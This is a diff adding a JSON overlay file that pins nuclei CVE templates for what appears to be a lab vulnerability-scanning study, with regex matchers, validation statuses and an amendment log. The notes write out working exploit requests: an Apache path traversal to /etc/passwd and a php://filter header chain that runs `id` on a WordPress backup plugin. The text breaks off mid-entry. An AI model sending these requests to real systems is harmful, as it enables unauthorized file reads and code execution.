@@ -1,0 +1,1568 @@
+{
+ "version": "fusion-v2/evidence-contracts-nuclei-3",
+ "notes": [
+  "Offline nuclei contract overlay for the D-091/D-092 scope (17 approved templates: 14 impact_confirmed, 2 existing config/reachability assertions, 1 unchanged 24917). SEPARATE document on purpose: the live contract config/evidence-contracts-live.json (v5) and the replay contract config/evidence-contracts.json are NOT amended. The runtime merges this overlay only when FUSION_V2_ENABLE_NUCLEI is on.",
+  "Every check transcribes the pinned template matcher and never re-implements it: true_when = the template match (=> impact_confirmed for an impact template, or the existing condition for a config/reachability template); a no-match is Unknown of that check (never False, one-sided: false_when is null everywhere).",
+  "D-092 classification: assertion=impact_confirmed is the D-072 path (b) claim (CVE-specific effect observed). p_secret_login_configured (24917) and p_config_object_readable (23752) are the EXISTING mapping conditions: those templates are config evidence, never impact. (CVE-2023-6553 moved from p_plugin_files_present to impact_confirmed under D-103; see the D-103 note.)",
+  "CVE-2024-28000 is SPLIT: block 1 (readme Stable tag + compare_versions) is a version branch and feeds B through the existing observe_wp_generator/readme path. Only blocks 2+3 (create user 201, PUT roles=administrator 200) are in true_when, so a version-only match cannot become impact_confirmed.",
+  "CVE-2021-41773 uses the DERIVED LFI-only artifact experiments/methods/nuclei/templates/derived/CVE-2021-41773-lfi.yaml (derived_of: CVE-2021-41773); its own sha256 is pinned here and in the catalog. The stock template stays blocked (CGI branch).",
+  "validation_status is the G7 gate and is factual: \"verified\" only where a saved control pair (affected match + fixed no-match) exists under experiments/methods/nuclei/scans*; otherwise \"pending\" (a True claim then stays Unknown until a control capture exists). No status was upgraded to make a verdict reachable.",
+  "State-changing templates (D-092 §7) carry their restore in the probe note: 25213 removes the uploaded file, 28121/3460/28000 remove the created user, 32243 restores the password, 10924 restores the session, 12641 is a no-match on the cohort config_off case. CVE-2023-6553 (D-103) is NOT state-changing: the filter chain uses resource=php://temp (memory-backed, no file written), it runs one read-only `id`, and the allowance records state_changing=false.",
+  "redirect = \"evidence\" everywhere: a 3xx (and its Location) is the observation; nothing is followed by the runtime. 32243's host-redirects/max-redirects are the template's own flags, allowed only for that sha by the pinned-stock gate and recorded, not executed by us.",
+  "No predicate value, label, B or prediction appears here.",
+  "D-093 §D5 (native smoke 2026-11-16): CVE-2021-41773's derived artifact sends the exact V12 GET GET /cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd (a read-only LFI file read; no /bin/sh, no CGI execution) and carries its own sha256 9c85e38a… in both this overlay and the catalog. That one request is authorised by a sha-scoped traversal allowance (runtime/policy.py TEMPLATE_TRAVERSAL_ALLOWANCE + runtime/nuclei_matchers.py), so the argv gate and the per-request policy agree; every other traversal, every /bin/sh and all CGI stay refused. The nginx ingress still answers it with 400 (correctly-attributed ingress limit).",
+  "D-094 (2026-11-17): nuclei_2020_25213.true_when is tightened in BOTH checks.nuclei_2020_25213 and probe_additions.CVE-2020-25213.nuclei_2020_25213 to require a non-empty added array (\"added\":[{) and the absence of errUploadFile/errPerm, so the saved failed-upload body (added:[] + errPerm) no longer matches; false_when stays null, ambiguity_when and otherwise are unchanged, and the stock template + nuclei_only baseline are untouched. probe_additions.CVE-2020-25213.nuclei_2020_25213.validation_status is pending (no genuine upload-success control), so G7 holds any impact_confirmed=True at Unknown. The env-gated runtime.profiles upload_success_contract override is removed: this JSON is the single source of truth for the witness.",
+  "D-103 (2026-11-20): nuclei_2023_6553 moves from REACHABILITY (p_plugin_files_present, readme + empty-body 200) to IMPACT (impact_confirmed). The check and the probe addition now name the DERIVED artifact experiments/methods/nuclei/templates/derived/CVE-2023-6553-impact.yaml (derived_of CVE-2023-6553, own sha256 c702fc6b…): ONE POST to /wp-content/plugins/backup-backup/includes/backup-heart.php whose Content-Dir header carries a php://filter chain that prepends exactly `<?php ob_end_flush();system(\"id\");die?>` — one hard-coded, read-only `id` (uid/gid), no /bin/sh script, no sh -c, no CGI, no webshell, no variable command, no payload file (resource=php://temp is memory-backed; state_changing=false). The flush+die form is the 2026-11-20 lab-driven revision: the earlier print-only `<?php system(\"id\");?>` measured a 0-byte body because backup-heart.php runs ob_start() -> require_once -> ob_end_clean(), which discards buffered output; ob_end_flush() ends that buffer and die terminates before ob_end_clean() runs. A full `while(ob_get_level()){ob_end_flush();}` loop was measured at 13 757 header bytes (above Apache's 8 190-byte LimitRequestFieldSize default), so it is not shipped; any nested buffer is still flushed by PHP at request shutdown. true_when requires a real id line (uid=<n>(<name>) gid=<n>(<name>)) AND status 200, so an empty-body 200 can never become impact. `empty_body_required` is dropped for this check (it belongs to the reachability witness). The request shape (a php:// wrapper in a request header) is refused by the pinned-stock gate for every artifact; only this sha256 is admitted via the sha-scoped TEMPLATE_FILTER_CHAIN_ALLOWANCE. validation_status is `pending`: the stock scans-v12 captures validate the old reachability template, not this derived impact artifact, so G7 holds any impact_confirmed=True at Unknown until a real affected-match/fixed-no-match control pair exists.",
+  "D-104 (2026-11-22): probe_additions.CVE-2023-6553.nuclei_2023_6553.validation_status is promoted pending -> verified on a measured control pair (D-104 ACCEPTED). Affected 1.3.7 cases `amh` (1.3.7 active) and `s8k` (1.3.7 inactive-files-present) -> nuclei MATCH on the derived impact artifact (sha256 c702fc6b…, rev.2 flush+die payload): HTTP 200 with the exact body `uid=33(www-data) gid=33(www-data) groups=33(www-data)` (54 B; matcher-status true). Fixed 1.3.8 case `24w` -> NO match (HTTP 200, body `Incorrect parameters.` 21 B; the filterChainFix strlen gate dies before the include), i.e. the affected-match + fixed-no-match pair the G7 convention requires. Raw captures: experiments/fusion-v2/arm-u/benchmark-n63/offline-review/6553-impact/rev2/artifacts/ (nuclei/{amh,s8k,24w}/, lab/ state snapshots, sync/ sha256 lists; SHA256SUMS verified). n=1: exactly one measurement per case (no repeated control); recorded and accepted per D-104. No other check's validation_status moved; the assertion (impact_confirmed), the matcher and every template/catalog/contract pin are unchanged. state_changing=false (file-less resource=php://temp; the before/after filesystem snapshots differ only in the header timestamp).",
+  "D-109 (2026-11-24): nuclei_2019_6340 (checks + probe_additions) now pin the DERIVED artifact experiments/methods/nuclei/templates/derived/CVE-2019-6340-hal.yaml (derived_of CVE-2019-6340, own sha256 8533a2d9…). Request, body (sha256 12a50908…, 588 bytes) and interpretation are unchanged from the stock template; the only additions are the headers Content-Type: application/hal+json and Accept: application/hal+json, which the Drupal 8 request-format negotiation requires (the stock template's POST measured 406 on all four states, a format rejection, not auth/href). The body still executes exactly one hard-coded read-only system(\"id\") - no /bin/sh, no sh -c, no CGI, no webshell, no variable command, no second request - inside the D-092/D-103 impact authorization; loopback-only and sha-scoped, with the template id binding it to CVE-2019-6340. The stock template keeps its own pin (6a345d9f…) and its bytes are unchanged. G7 stays `pending`: no control capture for this derived artifact exists yet.",
+  "v3 (2026-11-25, D-111 / GĐ4 P1b): the CVE-2019-6340 derived artifact is corrected to the lab-measured request — POST /node?_format=hal_json (collection), field_link Guzzle gadget with _links.type.href = {{BaseURL}}/rest/type/node/article, and the matcher uid=+gid=+groups= on HTTP 500 (not 200).  true_when now requires 500; ambiguity_when keeps the request-level rejections (301/302/400/401/403/404/406) and no longer swallows a 500.  The Authorization header is injected at dispatch time (runtime/auth_nuclei.py, sha-scoped) and is not part of the template, the request record or any model-visible field.  G7 stays `pending`.  No other check's interpretation, assertion or pin moved.",
+  "v3 promotion (2026-11-26, D-104/D-105 protocol, GĐ4 P4): probe_additions.CVE-2019-6340.nuclei_2019_6340.validation_status pending -> verified on the measured control pair (7fq 8.6.9 -> 500 + uid= match; 9j6 8.6.10 -> 500 generic no uid=; gc9 both-off -> 406; dnw REST-off/JSON:API-on -> 406), n=1/case, captures in targeted-gd4-p4-2026-11-25/raw/.  The document version stays `…-nuclei-3` (same practice as D-094/D-103/D-104 within v2: the version names the shape, the amendment log names the promotion).  No matcher/true_when/assertion/request and no other CVE changed.",
+  "D-114 (2026-11-26, ACCEPTED): CVE-2019-6340 gains a SECOND impact check, nuclei_2019_6340_jsonapi, pinning the derived JSON:API artifact 7d758af7… (POST /jsonapi/node/article, Content-Type/Accept application/vnd.api+json, field_link {uri, options} gadget, matcher uid=+gid=+groups= AND status 500). The REST/HAL check nuclei_2019_6340 (520cca13…, verified in d102) is byte-identical and still the first delivery path; the adapter binds the runner per CHECK (the catalog entry's new `alternates` list) because one CVE now has two pinned files. The G7 status is `verified` on the measured pair dnw (8.6.9 JSON:API on -> 500 + uid=) / dev-8610-jsonapi (8.6.10 + contrib jsonapi -> 500, no uid=), captures under gd4-jsonapi-preflight-2026-11-26/.  The document version stays `…-nuclei-3` (the version names the shape; the amendment log names each change).  No other check, request, matcher or CVE is altered."
+ ],
+ "checks": {
+  "nuclei_2014_3704": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+500\\b(?=.*?PDOException)(?=.*?c8c605999f3d8352d7bb792cf3fdb25b)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:200|301|302|403|404)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2014-3704.yaml (sha256 7a1489c7fb84…), matcher: word:body PDOException AND md5(999999999)=c8c605999f3d8352d7bb792cf3fdb25b, status 500; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2014-3704",
+    "template_rel": "http/cves/2014/CVE-2014-3704.yaml",
+    "template_sha256": "7a1489c7fb8404e5c59a3874ab0f7f4f730eac01d3abed3c38faf6de1fcf82fe",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2018_7600": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?root:[^\\r\\n:]*:0:0:)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2018-7600.yaml (sha256 e1b6bd9bb4fd…), matcher: regex:body root:.*:0:0: AND status 200; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2018-7600",
+    "template_rel": "http/cves/2018/CVE-2018-7600.yaml",
+    "template_sha256": "e1b6bd9bb4fdcb6d450067e80b4535cdda3be55f630107571c3695b837fcd54f",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2019_10692": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?application/json)(?=.*?\"user_login\")(?=.*?\"user_pass\")(?=.*?\"user_nicename\")",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2019-10692.yaml (sha256 44a36b606231…), matcher: word:body \"user_login\"+\"user_pass\"+\"user_nicename\" (and), word:header application/json, status 200; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2019-10692",
+    "template_rel": "http/cves/2019/CVE-2019-10692.yaml",
+    "template_sha256": "44a36b606231bf5bec2097884773404fb0713584b3dd8e7a1942b5044836e2ac",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2019_6340": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+500\\b(?=.*?uid=)(?=.*?gid=)(?=.*?groups=)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|406)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/derived/CVE-2019-6340-hal.yaml (sha256 520cca13…, derived_of CVE-2019-6340; stock CVE-2019-6340.yaml sha256 6a345d9f… unchanged), request: POST /node?_format=hal_json (collection) + Content-Type/Accept application/hal+json, Authorization injected at dispatch time (D-111 §4, runtime/auth_nuclei.py, sha-scoped), body = field_link Guzzle FnStream/HandlerStack gadget ({{BaseURL}}/rest/type/node/article), matcher: word:body uid=+gid=+groups= (and) AND status 500 — the measured 8.6.9 signature (gd4-preflight-2026-11-25)",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2019-6340",
+    "template_rel": null,
+    "template_sha256": "520cca139e491aa6b388252c6071df17538255ae2f513d75850be25e9d8b5105",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   },
+   "derived_of": "CVE-2019-6340"
+  },
+  "nuclei_2020_12641": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?Roundcube Webmail Installer)(?=.*?config file was saved successfully)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2020-12641.yaml (sha256 1dd26bf829cb…), matcher: word:body \"Roundcube Webmail Installer\"+\"The config file was saved successfully\" (and), status 200; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2020-12641",
+    "template_rel": "http/cves/2020/CVE-2020-12641.yaml",
+    "template_sha256": "1dd26bf829cbc0685321cf016709728257e57d15bd6dc90c7d13bda4a7b8b9fa",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2020_25213": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?application/json)(?=.*?\"added\"\\s*:\\s*\\[\\s*\\{)(?!.*?errUploadFile)(?!.*?errPerm)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2020-25213.yaml (sha256 807e1ba2f1f4…), matcher: word:body poc.txt+added (and), word:header application/json, status 200; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2020-25213",
+    "template_rel": "http/cves/2020/CVE-2020-25213.yaml",
+    "template_sha256": "807e1ba2f1f4023a3e56169ca404f7f6265a9118b9ccec05fc4281d257fe290d",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_24917": {
+   "assertion": "p_secret_login_configured",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+30[12378]\\b.*?^Location:\\s*(?![^\\r\\n]*wp-login\\.php)[^\\r\\n]*redirect_to=%2Fwp-admin%2Fsomething&reauth=1",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:200|401|403|404|500)\\b)|(?:^Location:\\s*[^\\r\\n]*wp-login\\.php)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "contract_ref": "D-073 (PROPOSED) + experiments/methods/nuclei/templates/CVE-2021-24917.yaml (template_sha256 28425602…), matcher dsl:!contains(location,'wp-login.php') AND word:redirect_to=%2Fwp-admin%2Fsomething&reauth=1"
+  },
+  "nuclei_2021_41773": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?root:[^\\r\\n:]*:0:0:)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/derived/CVE-2021-41773-lfi.yaml (sha256 9c85e38af6e8…), matcher: regex:body root:.*:0:0: AND status 200 (the V12 GET GET /cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd -- a read-only file read through the Apache 2.4.49 alias-traversal, no /bin/sh, no CGI execution); D-091/D-092/D-093",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2021-41773",
+    "template_rel": null,
+    "template_sha256": "9c85e38af6e811bf64f4be930804820ee0890d64538845089babd7b94a6943bc",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   },
+   "derived_of": "CVE-2021-41773"
+  },
+  "nuclei_2022_21661": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?text/html)(?=.*?WordPress database error:)(?=.*?error in your SQL syntax)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2022-21661.yaml (sha256 df0a1983452a…), matcher: dsl status_code==200 AND contains(content_type,\"text/html\") AND contains(body,\"WordPress database error:\") AND contains(body,\"error in your SQL syntax\"); D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2022-21661",
+    "template_rel": "http/cves/2022/CVE-2022-21661.yaml",
+    "template_sha256": "df0a1983452a0d8312f328b9aa20bc37013e67dbf5bab729a24801591e99f7e5",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2023_23752": {
+   "assertion": "p_config_object_readable",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?application/(?:vnd\\.api\\+)?json)(?=.*?\"links\":)(?=.*?\"attributes\":)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2023-23752.yaml (sha256 53c00dae5cf2…), matcher: word:body \"links\":+\"attributes\": (and), word:header application/json or application/vnd.api+json, status 200; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2023-23752",
+    "template_rel": "http/cves/2023/CVE-2023-23752.yaml",
+    "template_sha256": "53c00dae5cf2423d21b2bcdad40066203562eabc506447f790b51301bda75802",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2023_2745": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?DB_NAME)(?=.*?DB_PASSWORD)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2023-2745.yaml (sha256 148321b8f61b…), matcher: flow http(1)&&http(2): block1 contains(body,\"/wp-content/plugins\") internal; block2 contains_all(body,\"DB_NAME\",\"DB_PASSWORD\") and status_code==200; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2023-2745",
+    "template_rel": "http/cves/2023/CVE-2023-2745.yaml",
+    "template_sha256": "148321b8f61b31d4f2fd53bc67cc711b9fdd671ab09340c85098b9f6c08f3400",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2023_28121": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+201\\b(?=.*?application/json)(?=.*?\"registered_date\":)(?=.*?\"username\":)(?=.*?\"email\":)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:200|301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2023-28121.yaml (sha256 42bebcaacd3f…), matcher: word:body \"registered_date\":\"username\":\"email\": (and), word:header application/json, status 201; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2023-28121",
+    "template_rel": "http/cves/2023/CVE-2023-28121.yaml",
+    "template_sha256": "42bebcaacd3fef760ad41ac102f375bbd72362fe9924b57368be7c8502a35c18",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2023_32243": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?\"success\":true)(?=.*?\"data\":)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2023-32243.yaml (sha256 aea91a9a6484…), matcher: word:body_6 \"success\":true+\"data\": (and); payloads password={{randstr}}; host-redirects/max-redirects 2; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2023-32243",
+    "template_rel": "http/cves/2023/CVE-2023-32243.yaml",
+    "template_sha256": "aea91a9a6484bd2d378365ec2444db7dcd20f3bb59a5fb033573193589fa0cc6",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2023_3460": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)(?=.*?ultimate member)(?=.*?HTTP/1\\.[01]\\s+302\\b)(?=.*?wordpress_logged_in_[a-z0-9]{32})",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:200|400|401|403|404|500)\\b)(?=[\\s\\S]*?HTTP/1\\.[01]\\s+(?!302\\b)\\d{3}\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2023-3460.yaml (sha256 cedfa72fc889…), matcher: dsl contains(to_lower(body_1),\"ultimate member\") AND regex(\"wordpress_logged_in_[a-z0-9]{32}\",header_4) AND status_code_4==302; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2023-3460",
+    "template_rel": "http/cves/2023/CVE-2023-3460.yaml",
+    "template_sha256": "cedfa72fc889a604e7ebfef65d51c34eb60c384caed875ed0ed061d10508bd72",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2023_6553": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)HTTP/1\\.[01]\\s+200\\b(?=.*?uid=[0-9]+\\([^)\\r\\n]+\\)[ ]+gid=[0-9]+\\([^)\\r\\n]+\\))",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/derived/CVE-2023-6553-impact.yaml (sha256 c702fc6b780b…), matcher: regex:body uid=<n>(<name>) gid=<n>(<name>) AND status 200; one POST to backup-heart.php whose Content-Dir header carries the php://filter chain that executes exactly one hard-coded read-only `id` (file-less, resource=php://temp, state_changing=false); D-103",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2023-6553",
+    "template_rel": null,
+    "template_sha256": "c702fc6b780b9122157209dd86ae94efc2e74c8208222c01eaea783517a0b083",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   },
+   "derived_of": "CVE-2023-6553"
+  },
+  "nuclei_2024_10924": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)(?=.*?\"redirect_to\":\"\\\\/wp-admin\\\\/\")(?=.*?Personal Options)(?=.*?text/html)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
+   "contract_ref": "experiments/methods/nuclei/templates/CVE-2024-10924.yaml (sha256 f7b207984a48…), matcher: flow http(1)&&http(2)&&http(3): block3 word:body \"Personal Options\" AND word:part=content_type text/html; D-091/D-092",
+   "tool": {
+    "name": "nuclei",
+    "template_id": "CVE-2024-10924",
+    "template_rel": "http/cves/2024/CVE-2024-10924.yaml",
+    "template_sha256": "f7b207984a4882fb87d0c549dc71762ed182a09b6bf69b5e596661ab7b54130e",
+    "binary_sha256": "c49588140f357cbdddd5436dec11201953a4c5390faeec90777f9ee2cfd70251",
+    "nuclei_version": "v3.11.1",
+    "templates_commit": "ecfecad2dec6d5d0ea506b8a3329f0e5a0f792f5"
+   }
+  },
+  "nuclei_2024_28000": {
+   "assertion": "impact_confirmed",
+   "redirect": "evidence",
+   "extract": null,
+   "true_when": {
+    "pattern": "(?s)(?=.*?HTTP/1\\.[01]\\s+201\\b)(?=.*?HTTP/1\\.[01]\\s+200\\b)(?=.*?\"first_name\")(?=.*?\"registered_date\")(?=.*?administrator)",
+    "on": "excerpt"
+   },
+   "false_when": null,
+   "ambiguity_when": {
+    "pattern": "^(?:HTTP/1\\.[01]\\s+(?:301|302|400|401|403|404|500)\\b)",
+    "on": "excerpt"
+   },
+   "version_from": null,
+   "otherwise": "Unknown",
+   "body_required": true,
